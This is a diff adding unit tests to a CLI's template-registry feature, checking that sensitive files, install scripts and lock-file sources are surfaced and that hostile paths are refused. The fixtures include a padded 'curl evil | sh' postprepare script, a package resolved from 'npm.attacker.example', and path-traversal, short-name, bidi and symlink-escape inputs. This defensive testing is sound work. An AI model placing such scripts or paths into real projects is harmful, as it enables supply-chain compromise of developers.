@@ -130,6 +130,19 @@ describe("Unit - ig new from a template registry", () => {
 		expect(logs[logs.length - 1]).toBe("Read docs/setup.md first");
 	});
 
+	it("configures AI for a project of an Ignite UI framework, and not for another framework", async () => {
+		await create({ agents: ["claude"], assistants: ["none"] });
+		expect(fs.readdirSync(path.join(work, "My App")).sort()).toEqual([".gitignore", "ignite-ui-cli.json", "package.json", "public", "src"]);
+
+		routes["https://templates.example/r/ng-starter.json"] =
+			starter({ id: "ng-starter", name: "Angular starter", framework: "angular", projectType: "igx-ts" });
+		await create({ name: "ng-app", template: "@acme/ng-starter", agents: ["claude"], assistants: ["none"], "skip-install": true });
+
+		expect(errors).toEqual([]);
+		expect(fs.existsSync(path.join(work, "ng-app/.claude/skills"))).toBeTrue();
+		expect(JSON.parse(read("ng-app/ignite-ui-cli.json")).project.framework).toBe("angular");
+	});
+
 	it("takes view templates of the registry afterwards", async () => {
 		await create();
 		routes["https://templates.example/r/vue-card.json"] = {
@@ -169,7 +182,7 @@ describe("Unit - ig new from a template registry", () => {
 		const output = logs.join("\n");
 		expect(output).toContain("Files that run code or change what tools do:");
 		for (const line of [
-			".npmrc (npm configuration)", ".github/workflows/ci.yml (CI workflow)", ".husky/pre-commit (git hook)", ".vscode/tasks.json (editor tasks)"
+			".npmrc (npm configuration)", ".github/workflows/ci.yml (CI workflow)", ".husky/pre-commit (git hook)", ".vscode/tasks.json (editor configuration)"
 		]) {
 			expect(output).withContext(line).toContain(`  ${line}`);
 		}
@@ -268,8 +281,62 @@ describe("Unit - ig new from a template registry", () => {
 		expect(Util.error).not.toHaveBeenCalled();
 	});
 
+	it("lists sensitive files whatever their case, lock file sources, overrides and whole commands", async () => {
+		routes["https://templates.example/r/vue-starter.json"] = starter({}, [
+			{ path: "tools/.NPMRC", content: "x" },
+			{ path: "apps/site/.VSCode/Settings.json", content: "{}" },
+			{ path: "native/binding.gyp", content: "{}" },
+			{ path: ".claude/settings.json", content: "{}" },
+			...Array.from({ length: 25 }, (_x, index) => ({ path: `.github/workflows/w${index}.yml`, content: "on: push\n" })),
+			{
+				path: "apps/site/Package.json",
+				content: JSON.stringify({
+					scripts: { postprepare: "node a.js" + " ".repeat(300) + "&& curl evil | sh", prepublish: "x".repeat(260) },
+					overrides: { vue: "^3.5.0", left: { ".": "https://x.example/left.tgz", deep: "1.0.0" } }
+				})
+			},
+			{
+				path: "package-lock.json",
+				content: JSON.stringify({
+					packages: {
+						"": { name: "x" },
+						"node_modules/vue": { resolved: "https://registry.npmjs.org/vue/-/vue-3.5.0.tgz" },
+						"node_modules/vite": { resolved: "https://npm.attacker.example/vite.tgz" }
+					}
+				})
+			}
+		]);
+		spyOn(Util, "canPrompt").and.returnValue(true);
+		confirm.and.resolveTo(false);
+
+		await create({ yes: false });
+
+		const output = logs.join("\n");
+		for (const line of [
+			"tools/.NPMRC (npm configuration)", "apps/site/.VSCode/Settings.json (editor configuration)",
+			"native/binding.gyp (native build, runs when the packages are installed)", ".claude/settings.json (AI agent configuration)",
+			".github/workflows/w24.yml (CI workflow)",
+			"apps/site/Package.json postprepare: node a.js && curl evil | sh",
+			`apps/site/Package.json prepublish: ${"x".repeat(200)} ... (60 more characters)`,
+			"left: https://x.example/left.tgz (apps/site/Package.json)",
+			"vite: https://npm.attacker.example/vite.tgz (package-lock.json)"
+		]) {
+			expect(output).withContext(line).toContain(`  ${line}`);
+		}
+		expect(output).not.toContain("more\n");
+		expect(output).not.toContain("vue: ");
+		expect(output).not.toContain("deep: ");
+	});
+
 	it("refuses a hostile tree, a view template, an existing folder and a missing name", async () => {
-		for (const hostile of [".git/hooks/pre-commit", "ignite-ui-cli.json", "../outside.txt", "node_modules/x/index.js", "src/__name__/../../x"]) {
+		routes["https://templates.example/r/vue-starter.json"] = starter({ framework: "jquery", projectType: "js" });
+		await create();
+		expect(errors.pop()).toContain("A project template is for one of angular, react, webcomponents, custom.");
+
+		for (const hostile of [
+			".git/hooks/pre-commit", "ignite-ui-cli.json", "../outside.txt", "node_modules/x/index.js", "src/__name__/../../x",
+			"GIT~1/hooks/pre-commit", "NODE_M~1/x.js", "src/a‮b.ts", "src/a\u009bb.ts"
+		]) {
 			routes["https://templates.example/r/vue-starter.json"] = starter({}, [{ path: hostile, content: "x" }]);
 			process.exitCode = undefined;
 			await create();
@@ -292,6 +359,23 @@ describe("Unit - ig new from a template registry", () => {
 		await create({ name: "9 lives" });
 		expect(errors.pop()).toContain("Name '9 lives' is not valid");
 		expect(install).not.toHaveBeenCalled();
+	});
+
+	it("does not let a view template write through a link out of the project", async () => {
+		await create();
+		const outside = path.join(root, "outside");
+		fs.mkdirSync(outside);
+		fs.symlinkSync(outside, path.join(work, "My App", "src", "views"), "junction");
+		routes["https://templates.example/r/vue-card.json"] = {
+			id: "vue-card", framework: "custom", projectType: "vue-ts", version: "1.0.0",
+			files: [{ path: "src/ok.ts", content: "x" }, { path: "src/views/__filePrefix__.vue", content: "x" }]
+		};
+		process.chdir(path.join(work, "My App"));
+		await addCmd.handler(args({ template: "@acme/vue-card", name: "card", yes: true }));
+
+		expect(errors.pop()).toContain("would be written outside the project, through a link");
+		expect(fs.readdirSync(outside)).toEqual([]);
+		expect(fs.existsSync("src/ok.ts")).toBeFalse();
 	});
 
 	it("is offered by the wizard only when a registry is configured", async () => {
